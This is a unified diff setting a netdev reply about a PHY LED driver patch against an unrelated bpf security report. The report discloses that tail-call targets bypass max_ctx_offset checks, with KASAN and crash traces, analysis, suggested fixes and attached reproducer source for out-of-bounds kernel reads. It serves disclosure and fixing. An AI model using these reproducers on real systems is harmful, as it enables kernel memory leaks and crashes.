@@ -1,100 +1,77 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.208.46
-ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=pass;
-	t=1796460975;
-	b=RNQDP1pNtiIPRhcTV8HX4q9owFTwHttnuNhWFwt/bzs3iYEapzsmneudlb28AS4h++0q
-	 4MkauJt5Gva3VBBoV5dVKIp3qZkuvMMw5C6iI/slWSYqm82HD+cnGZxMWknM/XC4pGvT/
-	 eGBpCffnsFj1gbM8w+hlMPC4C4YbqJnmvscdfS0t3V/xvFszxMIUE8uN6G766hku0cXBT
-	 N+W6XREH6vVSVjbKSuDfpUmcNASxvkwZLj2T9xuqy4Kb2BZ5QTbAIyqG9YKhTH9gIvdCd
-	 WQS2kiquO7Rwd6n0xcwSsb/QgXKMxeoxnecKSq6XFvayx7vGg/t6vZ3TnMpG1+nBTag==
-ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1796460975;
-	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
-	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:
-	 MIME-Version:References:In-Reply-To:From:Date:X-Gm-Features:
-	 Message-ID:Subject:To:Cc:Content-Type:Content-Transfer-Encoding;
-	bh=zs4EEzYmll6v5r2Qx6B7TJ9R3L2OVnSPt6aRmNgMLIY=;
-	b=fq32w3Je2jyRCiIYB+sq8dyKMqRYopWZ/a8d1iPwWOYGLGrdrRZUOfB6qRV3YY+jxc5h
-	 2wkuNVcjC7kjCySFyyJhk3sw42AAWCvEUW0ZdTOGEaLtrkW/753yGkp9Y3+xFgETtjBoZ
-	 8iV3WgZr6wiN+AkbfU6KMYd1y57G6jeSh/KRnYK8k2LSU8j1rT0OCYsIi29xxgRQ0v08o
-	 +C9nk3Ler14Jul1PuUCBtXwZdHRMipfK7zy0x8zWqHNmfRXpYGSzZ0Fnz2O6SgOHhOwk9
-	 yXN2ZgObHmHsKgZD4uX1Z89q94DCUL0jZ51Mn0rGSfYGAmukgeNXqaTRQOugbeuSG6A==
-ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
-	dmarc=pass header.from=gmail.com;
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=74.125.82.175
+ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
+	t=1796461591;
+	b=ZiKvOcGO+zGfhI5BKMOq3rAAsO5bm8IqwqNYXQ7ruViTffXn3/FllLnc9NKMMsCS1nmn
+	 l+Df4wrpeIlUmFKDEyW2kgPnoHawthcGF0035v8KRjrGEoSklejOispaq/rL8dXMD2jnm
+	 fW7zyAZ8OsJXKmcr+YPNlXvNyCX2vJJvzNXjQi9UB6MmkWeusthT7rLZOfF5ABJYJTplJ
+	 To16QbGWXqELh9VunvEu1AJF3+Ee5ssh9d+UENyVFqoCkSdRcpl0OkGPTciRR5r6ULItJ
+	 KZhZJ6R8MQE9cMsmagn38kxPcIIkhtzB3JQ9JcSfGRdhXTop89dYL14p5F9u/Avf9HA==
+ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1796461591;
+	h=DMARC-Filter:Received:X-Google-DKIM-Signature:X-Forwarded-Encrypted:
+	 X-Gm-Message-State:X-Gm-Gg:X-Received:Received:Date:From:To:Cc:
+	 Subject:Message-ID:MIME-Version:Content-Type:Content-Disposition;
+	bh=iByrmULCui+Qp5hnkPh0S/OOUo+iBQXs4pe0lWwfPiM=;
+	b=Eft8motvhSN/Owp+YmCWRQ/0cxlF9vD/LAw9fEbp4mgljr6f1XXVihCnMCuJKvLwlY4g
+	 WDmqSBOJzUERKxNVG01bk9f5yQwrwbCkXy+KFRKQzjayYvmHKIyWgXEkwa2JVa5/l4ttg
+	 C4V6BpjeRZfeaosux7+PSgTy03t7bfq+qrN2FRY4HGGeSzAb8WmhY8GwfkOHVtksDpWv8
+	 j1OSwu41yAJWaXyJYW7rnC2aUZin0y1SMn5FNA5WxpoEKm+RwzCy/eHCQdewOEVxyStVv
+	 WTTJ+MpjU31s46mW6HpJB0YQItuR9iZBJmmOpVcvWwsRsX8TZq6Rw2N2pt33hrbpgTQ==
+ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
+	dmarc=fail header.from=ubuntu.com;
 	spf=pass smtp.mailfrom=gmail.com;
-	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b="RAZZ4/Qr";
-	arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.208.46
-Received: from mail-ed1-f46.google.com (mail-ed1-f46.google.com [209.85.208.46])
+	arc=none smtp.remote-ip=74.125.82.175
+Received: from mail-dy1-f175.google.com (mail-dy1-f175.google.com [74.125.82.175])
 	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id DC4CF606A322
-	for <netdev@vger.kernel.org>; Sat,  5 Dec 2026 08:56:14 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org DC4CF606A322
-Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=gmail.com
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 60378606A32F
+	for <netdev@vger.kernel.org>; Sat,  5 Dec 2026 09:06:30 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 60378606A32F
+Authentication-Results: smtp.subspace.kernel.org; dmarc=fail (p=none dis=none) header.from=ubuntu.com
 Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=gmail.com
-Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=RAZZ4/Qr
-Received: by mail-ed1-f46.google.com with SMTP id 4fb4d7f45d1cf-6b87a92c17eso2207158a12.3
-        for <netdev@vger.kernel.org>; Sat, 05 Dec 2026 00:56:14 -0800 (PST)
-ARC-Seal: i=1; a=rsa-sha256; t=1796460973; cv=none;
-        d=google.com; s=arc-20260327;
-        b=GkjSt2bqvbyxlp0f4e+V3KBSFSK67EtGLE9ULC1mEnEYQCBU5itXgj4rH69XnPBBxo
-         ZfSHXvKIN5SIojF4AfA2ca8+g2PkhZLZ8gZleWH8/sxWv50BYh3BX+JF9VvqGeGItXNd
-         aGvfwT6lx08ETQvyv329fL/wT03eH0OzrlaWJzYxzE/0SC7Jxs0I2HQW6N7v/2QI7W1x
-         lEaS1XFTtyKrM+JV3PWuER6pSRDtg5fOgUCGd2mpK/7uyhQGJE88udj+olHRkKwzq2cT
-         8QsjDVWRk5f7fc13hWrKItav9ikveBnJERs3f18Kn1+2et/DS5uOZma5cALKsuuMjFGl
-         7cSA==
-ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=google.com; s=arc-20260327;
-        h=content-transfer-encoding:cc:to:subject:message-id:date:from
-         :in-reply-to:references:mime-version:dkim-signature;
-        bh=zs4EEzYmll6v5r2Qx6B7TJ9R3L2OVnSPt6aRmNgMLIY=;
-        fh=jsugUKUrhCSuNMOQlcHpCD7/ZHFgb+BZCrB2QbGocQs=;
-        b=KUlxTe3qE4qj4Qv3gJ5aTZo5b81OsMoKJC0lb3FDUvHJv03n2eaUkCDTi/yfyqHXp5
-         DTuD1ibxRvGHz+MC70s3i/6cgEXoBSrPlOQqBGZKQeP5hP70Y556dBG+K3800S5nAoJz
-         fL1GTrzNVBFpd/SdEts7oaMYLE3Fcy09FY6C8RvTeWoMWp2RNvrUzs/dj6cfnR5sVrX4
-         vudBAkunneUtRCX578QO/V3ixXWziWLvlSiQaSJz+QChGuftxQUc5T80fD76OYTRFLx4
-         ru3d6UUv+4nCLkoO47G20B1cORdkYrHfEvwxZzNg+/vj9ELAKPbV7mesx1f6pLkgMS/N
-         wVzw==;
-        darn=vger.kernel.org
-ARC-Authentication-Results: i=1; mx.google.com; arc=none
-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=gmail.com; s=20260707; t=1796460973; x=1797065773; darn=vger.kernel.org;
-        h=content-transfer-encoding:content-type:cc:to:subject:message-id
-         :date:from:in-reply-to:references:mime-version:from:to:cc:subject
-         :date:message-id:reply-to:content-type;
-        bh=zs4EEzYmll6v5r2Qx6B7TJ9R3L2OVnSPt6aRmNgMLIY=;
-        b=RAZZ4/QrwFpjPTYx2QEWrUC7EPVlSUjBfPBcoO+1y8HymGQaYw8TMrCt30M3oFg+G5
-         Gpm3bn5N5AvkLeX1fDOQhRO3P4s9ag0W4SpwcC2YBpzMp/4pJWVIzwNgIo0RF3uezADQ
-         kfgvBmSWYpjH03kX0gVVhV/ffMIfTrrPhFH+UD0TG4M/NpkSI+Z5vcxjOyxLVu2X4qIk
-         YNkwn6GU+sZ1BhLl8UkaOEeR7+CMsWuh2mEgGWCCkctshlXMuprh9joBAkPSDvyPc9Im
-         fEnHjO4eKeTawDqJ1FtPthRP+R9fCqbZrChXS3toQoWDN2j5kqcPhpu0lNCxCuqSulpx
-         YBJQ==
+Received: by mail-dy1-f175.google.com with SMTP id 5a478bee46e88-386ab9ab619so2844745eec.1
+        for <netdev@vger.kernel.org>; Sat, 05 Dec 2026 01:06:30 -0800 (PST)
 X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-        d=1e100.net; s=20260707; t=1796460973; x=1797065773;
-        h=content-transfer-encoding:content-type:cc:to:subject:message-id
-         :date:from:in-reply-to:references:mime-version:x-gm-gg
-         :x-gm-message-state:from:to:cc:subject:date:message-id:reply-to
-         :content-type;
-        bh=zs4EEzYmll6v5r2Qx6B7TJ9R3L2OVnSPt6aRmNgMLIY=;
-        b=j7OfdkCzwdowE11xdzdNjdbgsrYNdkRwGiIdqkJpx+cHH5/FmxH/taL7u/s4iNEy9q
-         z00Wy45T3vI4+lLs69GurWYh+5lvSuJioQCAhzzt1Zuq2YHeN1zxiiMnazgUZmxtB4oI
-         7GB5HTKjGqvqHMinjFUhj5zQfYeGZO845F1ngQaHpsoTjxR8VJhr0IEdYmJoYD+JWzPV
-         LJ3gryOp+84FZiPCdy7XRevzWngVuJ1Eko+SxCsTI9LqqZOEuLiTlHPTrY1RJgEFTASn
-         ghThplYBlwYQadoRI9kX1eiqkipFpT5j2wd1j1rEquFUscvV+lQwjqf4/OXWlrrB+SHs
-         a1iQ==
-X-Forwarded-Encrypted: i=1; AL+hErHKv9EeiVy3GSeR9SryOB0AcIrOTz25XO+KTStScXV2/b5jo7xAOEFbVOtE+rCqADUvR6Itm7s=@vger.kernel.org
-X-Gm-Message-State: AB4q+uE0Lxt5Z/GVpHtcm7XMjbYmCw2GXoOQDoyrZt9o1qMQUY7Eadbx
-	4zgbTljU+MbAl0QiM1yfAxnZLOz6aWjMxtBByHGhCW86RadC5K1au4VVHBxqoo7RjNC652kmcYs
-	IcXSBBMMHxTG4Xcm9n6BMEuVDPqHy91s=
-X-Gm-Gg: AZFdTZfCCZQosEaCQeLpjBpdqTdnYfrQcfKVKwp5iwguaeG1LI+iAkhiyug7eIo2T0g
-	l45c8pt3BmlJJuwn5/sCzMp/CLoXajnWxECTmyLHMdGU/pjA1Bs5tSpckS4VhlqeBSOkFpmm3GC
-	2awxvJw2HPY0vaekK4P+2kbYG1lKs41SRLNA8AEbxfiWCu4H0J4hPPa6I+H/iHMP0M4Ii2DdYsr
-	b+NAjNNoGTanItMJPmilkpqNPieuJdj+4AX6f57jDxKF2a+S5L83AyufoLERGz3WaIBCYqnv0A8
-	qEd364ERERL180Oro9UmlV1TVm1t9lP7fZmauzEWPn9g0LM3tfy3UjabTT2gU3jOfJtfevUJCC/
-	8VdwBDM39kDCIhMA4Uj6e0wU/UFJ4sNSNUM52Aw==
-X-Received: by 2002:a17:906:4789:b0:c2d:bae5:27d9 with SMTP id
- a640c23a62f3a-c5262520b82mr318114066b.46.1796460973210; Sat, 05 Dec 2026
- 00:56:13 -0800 (PST)
+        d=1e100.net; s=20260707; t=1796461589; x=1797066389;
+        h=content-disposition:content-type:mime-version:message-id:subject:cc
+         :to:from:date:x-gm-gg:x-gm-message-state:from:to:cc:subject:date
+         :message-id:reply-to:content-type;
+        bh=iByrmULCui+Qp5hnkPh0S/OOUo+iBQXs4pe0lWwfPiM=;
+        b=jGkZfWqkbS/t4/n7U5Ep6dDMTU+yAe24lR4j6ghcXJj9tPo2jiduO2AaY1oOz5kA6J
+         QD8F7mwvWlCo0Ip5cn/oZytg5m6gZpF2uodE39eEX4kR6j74nGUANVus4Y01AEMUAOeX
+         fKCr+FVc+5a3vUU/ECpxOdA4YSJ7I9vRIiJEiAw53E8QTnrK0AZPeh8MFQ0j/S9+0rsR
+         PM1C8eZnmmWO+Y3er357hitk4CanQKtJultRE0IJpgbMTejJw7USaF8Xel2u1zc8hqM1
+         yViWb/sJcMlw2pWYRt7rdezF0hW7ZENAusI3pL6LnDpX6YGXaZprtUKeTf3YhTNQRax4
+         wrTw==
+X-Forwarded-Encrypted: i=1; AL+hErFD70oMzeH3UpHUqjDIXV9Gu4oyn2icV9DT1DcSp2My4RGCtbTd+dph1V7tB3Nv1mpFs/DQWmM=@vger.kernel.org
+X-Gm-Message-State: APuU4Z9jpMh1u45DSxcjjXHd8BnnZrNeN5sH8oBeo2FyaGPuSshq/3Ys
+	Hjt8hZlDf5YdAfosNxbCi8dtWdY9cGaMouGkf+aoqtuXbkg57/nHopr/
+X-Gm-Gg: AZFdTZfnBi5YxIIWFiK96TV8L5jCkf7s/XicvTMcmoas3mk1Kcm1WYvrlq7GV/RiyYU
+	b9gBnu4oJNMld7+wfPoP9gsP75mM3pSL3Yv2MdlAGuE3abMBqaPU0/zrp5cQ7sJLPfVBUjUBWqS
+	5WZ/TZhkJzDSdDw/iT8LQ6OX+IVzeGK+vWTFvcP5LfVsxSy8PMb6vlLvIrBWVGB/iEwwP8RCVPY
+	IAaJUtA3qQ+5vh2qdrosKtSA8Y/GZ/aeMLMon+ylDcb310Lif0qhYFZgaf2wyqSCH1z33Mt27gS
+	f3yGVpMmiN6OGjn9B9IjyOF4ikAjMm53ZjDQXyJcSV8SnIDJTc9oJ1IqdMNy0YLZcX+vw1mfP3u
+	QcR/z3Xpl87z0NTHcwss2+Zzlp1Ye/c7pFhDIHl5OOSteNXQ5X/ugCIs6kOa076CKL1QliRTJqu
+	fHhHJVaRrHn8H0WMw8YhRBhemLsfFBriwAhjdxnQS1scBZpTksL2UpXJQktX4qTh2Dcp0h7bR4U
+	T5UjvF6UMQ6cf+yaIf0cdx4EaWi81VtBN5dNVdiW+IIk8wUDM467Jjk3VK/x3vHs9XFyape2Wu1
+	UU2mejKSkWR16tg=
+X-Received: by 2002:a05:701a:ccce:20b0:1b5:a8b5:34f with SMTP id a92af1059eb24-1b5d710abf9mr4008055c88.15.1796461589019;
+        Sat, 05 Dec 2026 01:06:29 -0800 (PST)
+Received: from x1c ([2406:7400:bb:fb44:feef:834d:2032:98d5])
+        by smtp.gmail.com with ESMTPSA id a92af1059eb24-1b5d6455949sm14883572c88.9.2026.12.05.01.06.24
+        (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
+        Sat, 05 Dec 2026 01:06:28 -0800 (PST)
+Date: Sat, 5 Dec 2026 14:36:20 +0530
+From: Pragyansh Chaturvedi <r41k0u@ubuntu.com>
+To: bpf@vger.kernel.org
+Cc: varunrmallya@gmail.com, kc@kcsrk.info, ngs@cse.iitm.ac.in,
+	ast@kernel.org, daniel@iogearbox.net, andrii@kernel.org,
+	eddyz87@gmail.com, yonghong.song@linux.dev, memxor@gmail.com,
+	netdev@vger.kernel.org, linux-kselftest@vger.kernel.org
+Subject: bpf: tail-call targets bypass max_ctx_offset checks (OOB read, KASAN
+ splats)
+Message-ID: <axPUDKyHAFXUXdp_@x1c>
 X-Mailing-List: netdev@vger.kernel.org
 List-Id: <netdev.vger.kernel.org>
 List-Post: <mailto:netdev@vger.kernel.org>
@@ -104,172 +81,452 @@ List-Unsubscribe: <mailto:netdev+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:netdev+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-References: <20261204081448.3199171-3-a.shimko.dev@gmail.com> <179646040477.3146.15286579704926683101@kernel.org>
-In-Reply-To: <179646040477.3146.15286579704926683101@kernel.org>
-From: Artem Shimko <a.shimko.dev@gmail.com>
-Date: Sat, 5 Dec 2026 11:56:02 +0300
-X-Gm-Features: Aa3M54qVI5aE9qaoXO-3ffki7jbQ2qVl_xiuCtHiTNSxLcpM_wVBOPP6zaMnxB8
-Message-ID: <CAOPX7471safL3bKM9Hx1FkeRG9gX-hYFi=skB95m3OYiA6E9Ag@mail.gmail.com>
-Subject: Re: [PATCH net-next v9 2/2] net: phy: dap8211r: add PHY LED control support
-To: netdev-bot+sashiko@kernel.org
-Cc: andrew@lunn.ch, hkallweit1@gmail.com, linux@armlinux.org.uk, 
-	davem@davemloft.net, edumazet@google.com, kuba@kernel.org, pabeni@redhat.com, 
-	robh@kernel.org, krzk+dt@kernel.org, conor+dt@kernel.org, 
-	maxime.chevallier@bootlin.com, pavel@ucw.cz, linux-kernel@vger.kernel.org, 
-	devicetree@vger.kernel.org, linux-leds@vger.kernel.org, 
-	netdev@vger.kernel.org
-Content-Type: text/plain; charset="UTF-8"
-Content-Transfer-Encoding: quoted-printable
+Content-Type: multipart/mixed; boundary="PD/GQNepS9SeH0VD"
+Content-Disposition: inline
 
-On Sat, Dec 5, 2026 at 11:46=E2=80=AFAM <netdev-bot+sashiko@kernel.org> wro=
-te:
->
-> Thank you for your contribution! Sashiko AI review found 1 potential
-> issue(s) to consider.
->
-> Critical: 0 =C2=B7 High: 0 =C2=B7 Medium: 1 =C2=B7 Low: 0
->
-> If you believe none of the issues are legitimate, please reply to each
-> issue of Medium severity or higher and explain why the AI is wrong.
-> If any of them are legitimate and you plan to respin, please let patchwor=
-k
-> know by including "pw-bot: cr" as a separate line at the end of your repl=
-y
-> (one such reply per series is enough).
->
-> - [Medium] dap8211r_led_hw_control_get() (drivers/net/phy/dap8211r.c:343)
->   can return a set of hardware-control rules that the hardware is not=E2=
-=80=A6
->
-> --
->
-> net: phy: dap8211r: add PHY LED control support
->
-> This adds LED support for the three LEDs on the DAP8211R PHY. It adds a
-> dap8211r_write_ext() helper and the led_brightness_set, led_hw_is_support=
-ed,
-> led_hw_control_set and led_hw_control_get callbacks. Brightness is driven
-> through the force mode bits in LED_COMCON, and hardware control is driven
-> through the per-LED LED_x_CON rule registers.
->
-> > diff --git a/drivers/net/phy/dap8211r.c b/drivers/net/phy/dap8211r.c
-> > index 1fe20efd394d7..c6d18312c8c34 100644
-> > --- a/drivers/net/phy/dap8211r.c
-> > +++ b/drivers/net/phy/dap8211r.c
->
-> [ ... ]
->
-> > @@ -114,6 +190,196 @@ static int dap8211r_modify_ext(struct phy_device =
-*phydev, u16 reg, u16 mask, u16
-> >       return ret;
-> >  }
-> >
->
-> [ ... ]
->
-> > +static int dap8211r_led_hw_control_get(struct phy_device *phydev, u8 i=
-ndex, unsigned long *rules)
-> > +{
-> > +     u16 led_reg;
-> > +     int led_mode =3D 0;
-> > +
-> > +     switch (index) {
-> > +     case DAP8211R_LED_ID_0 ... DAP8211R_LED_ID_2:
-> > +             led_reg =3D DAP8211R_LED_0_CON + index;
-> > +             break;
-> > +     default:
-> > +             return -EINVAL;
-> > +     }
-> > +
-> > +     led_mode =3D dap8211r_read_ext(phydev, led_reg);
-> > +     if (led_mode < 0)
-> > +             return led_mode;
->
-> [Severity: Medium]
-> Can this return rules that the hardware is not actually following?
->
-> This function only reads LED_x_CON. It never checks FORCE_EN(index) in
-> DAP8211R_LED_COMCON. So when the LED is in force mode, it still returns 0
-> along with whatever LED_x_CON happens to hold.
->
-> The led_hw_control_get description in include/linux/phy.h says the callba=
-ck
-> should "Set *@rules to how the HW is currently blinking" and return an er=
-ror
-> "if the current blinking cannot be represented in rules". The kernel-doc
-> above this function also promises -EOPNOTSUPP for that case.
->
-> netdev_trig_activate() trusts a 0 return:
->
-> drivers/leds/trigger/ledtrig-netdev.c:netdev_trig_activate() {
->     ...
->                         trigger_data->hw_control =3D true;
->                         set_device_name(trigger_data, name, strlen(name))=
-;
->
->                         rc =3D led_cdev->hw_control_get(led_cdev, &mode);
->                         if (!rc)
->                                 trigger_data->mode =3D mode;
->     ...
-> }
->
-> On this path, set_device_name() skips set_baseline_state(). That means
-> hw_control_set() is never called and FORCE_EN is never cleared.
->
-> This sequence looks like it would hit the problem:
->
->   echo none > trigger
->   echo 1 > brightness
->     dap8211r_led_brightness_set()
->       LED_x_CON =3D 0, FORCE_EN | FORCE_ON set
->   echo netdev > trigger   (PHY attached)
->     netdev_trig_activate()
->       hw_control_get() reads LED_x_CON =3D 0, returns 0 with mode =3D 0
->
-> After that, the trigger reports hardware control with no rules, but the L=
-ED
-> stays forced on. This lasts until a later mode, device_name or netdev eve=
-nt
-> calls hw_control_set().
->
-> The same thing would happen if firmware or a bootloader leaves FORCE_EN s=
-et
-> with non-zero LED_x_CON rules. Those rules would be reported as active wh=
-ile
-> the LED is forced.
->
-> Would it make sense to also read DAP8211R_LED_COMCON here and return
-> -EOPNOTSUPP when FORCE_EN(index) is set?
->
-> A related question is what happens when only half of a two-register updat=
-e
-> succeeds. In dap8211r_led_hw_control_set():
->
->         ret =3D dap8211r_write_ext(phydev, led_reg, led_mode);
->         if (ret)
->                 return ret;
->
->         return dap8211r_modify_ext(phydev, DAP8211R_LED_COMCON,
->                                    DAP8211R_LED_FORCE_EN(index), 0);
->
-> If the COMCON modify fails, the LED stays forced, but hw_control_get()
-> reports the new rules. set_baseline_state() also ignores the return value
-> of hw_control_set().
->
-> In dap8211r_led_brightness_set(), LED_x_CON is zeroed before the COMCON
-> modify. If that modify fails, the LED has lost its rules and is not in
-> force mode either.
->
-> Should either of these restore the first register when the second access
-> fails?
 
-ok
+--PD/GQNepS9SeH0VD
+Content-Type: text/plain; charset=us-ascii
+Content-Disposition: inline
 
-Checking DAP8211R_LED_FORCE_EN(index) in dap8211r_led_hw_control_get()
-and retrning -EOPNOTSUPP when force mode is active makes complete
-sense. I will add this check in v10.
+Subject: bpf: tail-call targets bypass max_ctx_offset checks on raw_tp and tracepoint paths (OOB read, KASAN splat)
 
-Regarding rolling back the first MDIO write if the second access
-fails: an MDIO error indicates a bus failure.
+The verifier records the furthest ctx byte a program may read in
+prog->aux->max_ctx_offset, and the raw_tp test_run, raw_tp attach, and
+tracepoint attach paths each refuse a program whose max_ctx_offset
+exceeds the ctx actually available.  Every one of those checks looks
+only at the program being run or attached; a PROG_ARRAY tail-call
+target is never checked.  A caller that never touches ctx keeps
+max_ctx_offset = 0, passes the gate, and tail-calls a target that
+reads far past the real buffer.  Commit 08c987904970 ("bpf: Give a
+syscall program the largest context when it does tail calls") closed
+this for the SYSCALL test_run path only.
 
-pw-bot: cr
+Verified live on bpf-next HEAD 289cd43f93ed (2026-12-03,
+Linux 7.4.0-rc4), x86-64, KASAN + BPF_JIT_KASAN.
+
+----------------------------------------------------------------------
+Path 1: raw_tp test_run (net/bpf/test_run.c, bpf_prog_test_run_raw_tp)
+ctx = memdup_user(ctx_in, ctx_size_in) with no tail_call_reachable
+padding.  Caller (max_ctx_offset 0) -> mid -> target (reads 96 bytes):
+
+  BUG: KASAN: slab-out-of-bounds in bpf_prog_..._target+0x2a/0x259
+  Read of size 8 at addr ffff88810486a818 by task ld-linux-x86-64/104
+  Not tainted 7.4.0-rc4-g289cd43f93ed #4
+   bpf_prog_..._target+0x2a/0x259
+   __bpf_prog_test_run_raw_tp+0x5b8/0x900
+   bpf_prog_test_run_raw_tp+0x42f/0x7e0
+   __sys_bpf+0x114e/0x5420
+   __x64_sys_bpf+0xd5/0x1f0
+  The buggy address belongs to the cache memdup_user-8 of size 8
+  The buggy address is located 16 bytes to the right of
+   allocated 8-byte region [ffff88810486a800, ffff88810486a808)
+
+----------------------------------------------------------------------
+Path 2: raw_tp attach (kernel/trace/bpf_trace.c, bpf_probe_register)
+Caller attached to sched_switch (3 args, 24-byte stack buffer)
+tail-calls a target reading 96 bytes:
+
+  BUG: KASAN: stack-out-of-bounds in bpf_prog_..._target+0x2e0/0x775
+  Read of size 8 at addr ffffc9000064f200 by task ld-linux-x86-64/112
+  Not tainted 7.4.0-rc4-g289cd43f93ed #4
+   bpf_prog_..._target+0x2e0/0x775
+   bpf_trace_run4+0x641/0xaa0
+   __schedule+0x1735/0x40f0
+  The buggy address belongs to stack of task ld-linux-x86-64/112
+   and is located at offset 128 in frame:
+  This frame has 2 objects:
+   [32, 64) 'run_ctx'
+   [96, 128) 'args'          <- read starts at the first byte past 'args'
+
+----------------------------------------------------------------------
+Path 3: tracepoint attach (kernel/events/core.c,
+__perf_event_set_bpf_prog; check is max_ctx_offset > tp arg size,
+attached program only).  Caller on sys_enter_nanosleep (32-byte
+stack buffer).
+
+With an 800-byte read the target program trips KASAN and then
+crashes the kernel, on a clean boot:
+
+  BUG: KASAN: stack-out-of-bounds in bpf_prog_..._target+0x4ae/0x211e
+  Read of size 8 at addr ffffc9000067fda0 by task ld-linux-x86-64/105
+  Not tainted 7.4.0-rc4-g289cd43f93ed-dirty #5
+   bpf_prog_..._target+0x4ae/0x211e
+   trace_call_bpf_faultable+0x745/0xaf0
+   perf_call_bpf_enter+0x167/0x2b0
+   perf_syscall_enter+0x334/0xcd0
+   trace_syscall_enter+0x62/0xb0
+   do_syscall_64+0x41f/0x4d0
+
+  BUG: unable to handle page fault for address: ffffc90000680000
+  #PF: supervisor read access in kernel mode
+  #PF: error_code(0x0000) - not-present page
+  Oops: 0000 [#1] SMP KASAN NOPTI
+  RIP: 0010:bpf_prog_..._target+0x1de7/0x211e
+   trace_call_bpf_faultable+0x745/0xaf0
+   perf_syscall_enter+0x334/0xcd0
+
+Note that trace_call_bpf_faultable() does not contain the read: the
+JITed target's plain ctx loads are not covered by the faultable
+wrapper, so the window runs off the task's vmalloc stack into the
+guard page.  This variant is therefore both a silent infoleak at
+small windows and a reliable kernel crash at larger ones.
+
+----------------------------------------------------------------------
+Reproducers (CAP_BPF+CAP_PERFMON):
+
+  make && ./rawtp_chain_leak ; ./rawtp_attach_leak ; ./tp_attach_bypass
+
+[sources attached]
+
+----------------------------------------------------------------------
+Analysis:
+
+All three gates validate only the attached/run program:
+
+  net/bpf/test_run.c:796        ctx_size_in < prog->aux->max_ctx_offset
+  net/bpf/test_run.c:808        memdup_user(ctx_in, ctx_size_in), no pad
+  kernel/trace/bpf_trace.c:2209 max_ctx_offset > num_args*8 (attach)
+  kernel/events/core.c:11896    max_ctx_offset > off        (attach)
+
+prog_fd_array_get_ptr() / __bpf_prog_map_compatible() gate tail-call
+targets on program type, sleepable, hook key, cgroup storage, but never
+on max_ctx_offset.vmax_ctx_offset was never added to that list.
+08c987904970 fixed the SYSCALL test_run instance of the same field, but
+the other three paths were out of its scope.
+
+Suggested fix:
+
+  Path 1: apply 08c987904970's treatment to bpf_prog_test_run_raw_tp()
+  (kvzalloc + pad to the max when the run program is
+  tail_call_reachable, mirroring the syscall path's
+  ctx_size_in < U16_MAX rejection).
+
+  Paths 2+3 are the design question: the buffer size is a property of
+  the hook, the requirement a property of arbitrary future tail-call
+  targets. Options:
+
+  (a) inflate the caller's max_ctx_offset to
+  U32_MAX when it contains bpf_tail_call (the fixup_tail_calls
+  pattern; correct but makes every tail-calling raw_tp/tp program
+  unattachable).
+
+  (b) zero-pad the on-stack arg buffers (bpf_trace_runN,
+  perf/tp enter) for tail-call-reachable callers.
+
+  (c) carry the real ctx size in the run context and bounds-check at
+  tail-call entry.
+
+The gap exists since PROG_ARRAY tail calls (04fd61ab36ec, 2015) met
+the max_ctx_offset checks. Every current release and bpf-next HEAD
+have it.
+
+Thanks
+Pragyansh and Varun
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/x-csrc; charset=us-ascii
+Content-Disposition: attachment; filename="rawtp_chain_leak.bpf.c"
+
+// SPDX-License-Identifier: GPL-2.0
+#include <linux/bpf.h>
+#include <bpf/bpf_helpers.h>
+
+struct {
+	__uint(type, BPF_MAP_TYPE_PROG_ARRAY);
+	__uint(max_entries, 2);
+	__type(key, __u32);
+	__type(value, __u32);
+} jmp_table SEC(".maps");
+
+__u64 sink;
+
+SEC("raw_tracepoint/sched_switch")
+int caller(void *ctx)			/* max_ctx_offset = 0 */
+{
+	bpf_tail_call(ctx, &jmp_table, 0);
+	return 0;
+}
+
+SEC("raw_tracepoint/sched_switch")
+int mid(void *ctx)			/* max_ctx_offset = 0 */
+{
+	bpf_tail_call(ctx, &jmp_table, 1);
+	return 0;
+}
+
+SEC("raw_tracepoint/sched_switch")
+int target(void *ctx)			/* max_ctx_offset = 96 */
+{
+	__u64 *a = ctx;
+
+#pragma clang loop unroll(full)
+	for (int i = 0; i < 12; i++)
+		sink += a[i];
+	return 0;
+}
+
+char LICENSE[] SEC("license") = "GPL";
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/x-csrc; charset=us-ascii
+Content-Disposition: attachment; filename="rawtp_chain_leak.c"
+
+// SPDX-License-Identifier: GPL-2.0
+/* raw_tp chain caller->mid->target reads 96 bytes from an 8-byte test_run ctx. */
+#include <errno.h>
+#include <stdio.h>
+#include <string.h>
+#include <bpf/bpf.h>
